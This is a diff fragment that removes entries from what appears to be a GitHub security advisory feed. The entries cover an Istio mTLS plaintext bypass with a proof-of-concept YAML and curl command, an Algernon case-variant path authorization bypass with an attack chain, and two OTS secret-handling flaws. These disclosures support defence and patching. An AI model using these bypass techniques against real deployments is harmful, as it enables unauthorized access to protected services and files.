-<li>Set the workload-level <code>PeerAuthentication</code> <code>mtls.mode</code> to <code>STRICT</code>, and use <code>portLevelMtls</code> with <code>PERMISSIVE</code> only for the ports that need plaintext.</li>
-<li>Add a namespace-level <code>STRICT</code> <code>PeerAuthentication</code> in the affected namespace.</li>
-</ul>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<ul>
-<li>Ambient mode. </li>
-<li>The mesh-wide <code>PeerAuthentication</code> in <code>istio-system</code> is <code>STRICT</code>, and the namespace has no <code>PeerAuthentication</code>.</li>
-</ul>
-<pre><code class="language-yaml">apiVersion: security.istio.io/v1
-kind: PeerAuthentication
-metadata:
-  name: workload-port-strict
-spec:
-  selector:
-    matchLabels:
-      app: workload
-  mtls:
-    mode: PERMISSIVE
-  portLevelMtls:
-    8443:
-      mode: STRICT
-</code></pre>
-<p>Send plaintext from a non-mesh client to port 8443:</p>
-<pre><code class="language-bash">curl -sv --max-time 5 http://workload:8443/
-</code></pre>
-<table>
-<thead>
-<tr>
-<th>Parent of STRICT</th>
-<th>Result</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>Mesh-wide STRICT (bug)</td>
-<td>HTTP 200, plaintext accepted</td>
-</tr>
-<tr>
-<td>Namespace-wide STRICT (control)</td>
-<td>Connection reset, rejected</td>
-</tr>
-</tbody></table>
-<p>In the bug case, ztunnel has no <code>converted_peer_authentication_workload-port-strict</code> policy, but the workload still references it by name.</p>
-<p><strong>Cause:</strong> in <code>convertPeerAuthentication()</code>, <code>A || (B &amp;&amp; C) || D</code> should be <code>A || (B &amp;&amp; (C || D))</code>. The mesh-level check (D) skips the port without the "workload-level unset" guard (B).</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/istio/istio/security/advisories/GHSA-rr2c-p22p-6r9r">https://github.com/istio/istio/security/advisories/GHSA-rr2c-p22p-6r9r</a></li>
-<li><a href="https://github.com/istio/istio/commit/03a427bc69a4621d2e6006c0f18bc873a6d23d3a">https://github.com/istio/istio/commit/03a427bc69a4621d2e6006c0f18bc873a6d23d3a</a></li>
-<li><a href="https://github.com/istio/istio/commit/30de921835cb2e1ca5ae4538cccc7b4f2beeaa29">https://github.com/istio/istio/commit/30de921835cb2e1ca5ae4538cccc7b4f2beeaa29</a></li>
-<li><a href="https://github.com/istio/istio/commit/33369baf78eb3219f712fe48e8074f90d51f0202">https://github.com/istio/istio/commit/33369baf78eb3219f712fe48e8074f90d51f0202</a></li>
-<li><a href="https://github.com/istio/istio/commit/7bc0eb20bc839d467968b426d73e42dd7addaba3">https://github.com/istio/istio/commit/7bc0eb20bc839d467968b426d73e42dd7addaba3</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.30.8">https://github.com/istio/istio/releases/tag/1.30.8</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.31.4">https://github.com/istio/istio/releases/tag/1.31.4</a></li>
-<li><a href="https://github.com/istio/istio/releases/tag/1.32.0">https://github.com/istio/istio/releases/tag/1.32.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-rr2c-p22p-6r9r">https://github.com/advisories/GHSA-rr2c-p22p-6r9r</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-rr2c-p22p-6r9r</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-04T22:07:09.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[github.com/xyproto/algernon] Algernon: Authorization bypass on case-insensitive filesystems]]></title>
-        <id>https://github.com/advisories/GHSA-vm84-8c4p-64hx</id>
-        <link href="https://github.com/advisories/GHSA-vm84-8c4p-64hx"/>
-        <updated>2026-12-04T21:14:58.000Z</updated>
-        <content type="html"><![CDATA[<h2 id="summary">Summary</h2>
-<p>Algernon's URL-prefix authorization gate matches its protected prefixes (<code>/admin</code>, <code>/repo</code>, <code>/data</code>) with <strong>case-sensitive</strong> <code>strings.HasPrefix</code>, while the exact same raw <code>req.URL.Path</code> is later resolved against the filesystem. On case-insensitive filesystems (Windows NTFS — always; macOS APFS/HFS+ — default), a request for <code>/Admin/secret.lua</code> evades every protected-prefix check, falls through to the public-prefix accept branch, and then resolves on disk to <code>admin/secret.lua</code>. The result is an <strong>unauthenticated bypass</strong> of the <code>/admin</code>, <code>/repo</code>, and <code>/data</code> authorization boundary, enabling read (and, for Lua files, execution) of protected content. The permission system is active in the <strong>default</strong> configuration.</p>
-<h2 id="root-cause">Root Cause</h2>
-<p>The permission gate <code>Rejected()</code> (default BoltDB backend: <code>vendor/github.com/xyproto/permissionbolt/v2/permissionbolt.go:118-149</code>; identical logic in <code>vendor/github.com/xyproto/permissions/permissions.go:136-171</code>) iterates protected prefixes with byte-exact <code>strings.HasPrefix(req.URL.Path, prefix)</code>:</p>
-<ul>
-<li><code>HasPrefix("/Admin/secret.lua", "/admin")</code> == <code>false</code> (byte <code>A</code> != <code>a</code>) → admin check skipped.</li>
-<li>No <code>/repo</code> / <code>/data</code> match either.</li>
-<li>The public loop then evaluates <code>HasPrefix("/Admin/secret.lua", "/")</code> == <code>true</code> (root is a default public prefix) → <code>return false</code> (accept).</li>
-</ul>
-<p>The identical mixed-case <code>req.URL.Path</code> is passed to <code>utils.URL2filename</code> (<code>engine/handlers.go:591</code>) and then to <code>os.Stat</code> / <code>os.Open</code> via <code>datablock.Exists</code>. On a case-insensitive filesystem the OS resolves <code>Admin/secret.lua</code> to the real <code>admin/secret.lua</code>. No case normalization occurs anywhere between the authorization gate and the filesystem read (the <code>ToLower</code> at <code>handlers.go:143</code> is applied only to compute the MIME extension, after the gate).</p>
-<h2 id="impact">Impact</h2>
-<p>Unauthenticated bypass of the <code>/admin</code>, <code>/repo</code>, <code>/data</code> authorization boundary on Windows and macOS deployments:</p>
-<ul>
-<li>Protected Lua under a protected prefix can be executed by requesting a case-variant path.</li>
-<li>Protected static content under those prefixes can be read.
-This is distinct from the NTFS alternate-data-stream / trailing-character source-disclosure issue (which lives in <code>FilePage</code>/<code>filepath.Ext</code> dispatch): this bypass is in the <code>Rejected()</code> permission-prefix matcher and requires a separate fix (case normalization of the path before prefix comparison).</li>
-</ul>
-<h2 id="attack-chain">Attack Chain</h2>
-<ol>
-<li>Entry: unauthenticated GET <code>/Admin/secret.lua</code> (or <code>/Repo/...</code>, <code>/Data/...</code>) on a Windows/macOS host.</li>
-<li>Gate: <code>Rejected()</code> iterates protected prefixes with case-sensitive <code>HasPrefix</code> → no protected match; public <code>/</code> prefix matches → accept.</li>
-<li>Resolve: <code>URL2filename</code> + <code>os.Open</code> resolve <code>Admin/secret.lua</code> to <code>admin/secret.lua</code> on the case-insensitive FS.</li>
-<li>Sink: protected file is read/executed and returned to the unauthenticated client.</li>
-</ol>
-<h2 id="bypass-evidence">Bypass Evidence</h2>
-<p><code>Rejected()</code> uses byte-exact <code>strings.HasPrefix</code>; no <code>ToLower</code> is applied to the path before prefix comparison. The existing NTFS-filename advisory's fix (rejecting <code>:</code>, trailing dot, trailing space in <code>FilePage</code>) does not normalize case and does not block this vector. Verified at HEAD.</p>
-<h2 id="suggested-fix">Suggested Fix</h2>
-<p>Lower-case (or otherwise canonicalize) <code>req.URL.Path</code> before comparing against protected prefixes in <code>Rejected()</code>, or refuse to serve files whose on-disk resolved path differs in case from the requested path.</p>
-<h2 id="affected-versions">Affected Versions</h2>
-<p>Algernon through v1.17.9 (latest release / HEAD).</p>
-<p>Reported by <strong>zx (Jace)</strong></p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/xyproto/algernon/security/advisories/GHSA-vm84-8c4p-64hx">https://github.com/xyproto/algernon/security/advisories/GHSA-vm84-8c4p-64hx</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-68548">https://nvd.nist.gov/vuln/detail/CVE-2026-68548</a></li>
-<li><a href="https://github.com/xyproto/algernon/commit/a94f4e37831073fe9872e6f4510d5ac16f4aa7da">https://github.com/xyproto/algernon/commit/a94f4e37831073fe9872e6f4510d5ac16f4aa7da</a></li>
-<li><a href="https://github.com/xyproto/algernon/releases/tag/v1.17.10">https://github.com/xyproto/algernon/releases/tag/v1.17.10</a></li>
-<li><a href="https://github.com/advisories/GHSA-vm84-8c4p-64hx">https://github.com/advisories/GHSA-vm84-8c4p-64hx</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-vm84-8c4p-64hx</uri>
-        </author>
-        <category label="severity" term="CRITICAL"/>
-        <published>2026-12-04T21:14:58.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[github.com/Luzifer/ots] OTS Expire override allows creation of non-expiring secrets despite configured maximum TTL]]></title>
-        <id>https://github.com/advisories/GHSA-6ppq-9x26-5r92</id>
-        <link href="https://github.com/advisories/GHSA-6ppq-9x26-5r92"/>
-        <updated>2026-12-03T21:33:02.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>OTS allows clients to override the configured secret expiry through the <code>expire</code> query parameter on the secret creation endpoint. When a server is configured with a positive <code>SECRET_EXPIRY</code> value, sending <code>expire=0</code> bypasses the configured maximum TTL and creates a secret without an expiration time.</p>
-<h3 id="impact">Impact</h3>
-<p>An unauthenticated remote attacker can create secrets that do not expire automatically, even when the instance operator configured a maximum secret lifetime through <code>SECRET_EXPIRY</code>.</p>
-<p>This bypasses the configured retention policy for unread secrets. The secret is still removed when it is read successfully, but if it is never read, it can remain stored indefinitely.</p>
-<p>The issue affects both Redis-backed and in-memory storage. In Redis, a zero expiration is passed to go-redis <code>Set</code>, which creates the key without an expiration. In the memory backend, zero duration similarly results in no expiry timestamp being set.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/Luzifer/ots/security/advisories/GHSA-6ppq-9x26-5r92">https://github.com/Luzifer/ots/security/advisories/GHSA-6ppq-9x26-5r92</a></li>
-<li><a href="https://github.com/Luzifer/ots/commit/035019e443819919190a0c1e4cd96e2ff33aa754">https://github.com/Luzifer/ots/commit/035019e443819919190a0c1e4cd96e2ff33aa754</a></li>
-<li><a href="https://github.com/Luzifer/ots/releases#release-v1.21.8">https://github.com/Luzifer/ots/releases#release-v1.21.8</a></li>
-<li><a href="https://github.com/advisories/GHSA-6ppq-9x26-5r92">https://github.com/advisories/GHSA-6ppq-9x26-5r92</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-6ppq-9x26-5r92</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-03T21:32:59.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[github.com/Luzifer/ots] OTS Redis storage backend allows non-atomic one-time secret retrieval under concurrent requests]]></title>
-        <id>https://github.com/advisories/GHSA-92r4-rpw3-7cwm</id>
-        <link href="https://github.com/advisories/GHSA-92r4-rpw3-7cwm"/>
-        <updated>2026-12-03T21:31:42.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>The Redis storage backend performs secret retrieval and deletion as two separate operations (<code>GET</code> followed by <code>DEL</code>). Under highly concurrent access to the same secret ID, more than one request may read the secret before it is deleted. This can violate the intended one-time-read property for Redis-backed deployments.</p>
-<h3 id="impact">Impact</h3>
-<p>This issue affects deployments using the Redis storage backend.</p>
-<p>The issue is theoretically exploitable by racing multiple requests against the same secret ID. In local laboratory testing, concurrent requests can retrieve the same secret more than once because deletion is not atomic.</p>
-<p>In real-world conditions, exploitation is not considered practical for confidentiality impact unless the attacker already knows the secret URL/ID and can precisely time requests within the very small interval between Redis <code>GET</code> and <code>DEL</code>, or can themselves issue concurrent requests for a secret they already possess access to. Therefore, this is best treated as a violation of the one-time-read guarantee under artificial race conditions rather than a practical remote disclosure vulnerability.</p>
-<h3 id="attack-requirements">Attack Requirements</h3>
-<p>An attacker would need:</p>
-<ul>
-<li>Knowledge of the secret ID / secret URL</li>
-<li>Network access to the OTS instance</li>
-<li>Ability to issue highly concurrent requests, or to race the legitimate recipient’s read request within a very small timing window</li>
-<li>The attacker cannot discover arbitrary secrets through this issue.</li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/Luzifer/ots/security/advisories/GHSA-92r4-rpw3-7cwm">https://github.com/Luzifer/ots/security/advisories/GHSA-92r4-rpw3-7cwm</a></li>
-<li><a href="https://github.com/Luzifer/ots/commit/035019e443819919190a0c1e4cd96e2ff33aa754">https://github.com/Luzifer/ots/commit/035019e443819919190a0c1e4cd96e2ff33aa754</a></li>
-<li><a href="https://github.com/Luzifer/ots/releases#release-v1.21.8">https://github.com/Luzifer/ots/releases#release-v1.21.8</a></li>
-<li><a href="https://github.com/advisories/GHSA-92r4-rpw3-7cwm">https://github.com/advisories/GHSA-92r4-rpw3-7cwm</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-92r4-rpw3-7cwm</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-03T21:31:42.000Z</published>
     </entry>
 </feed>
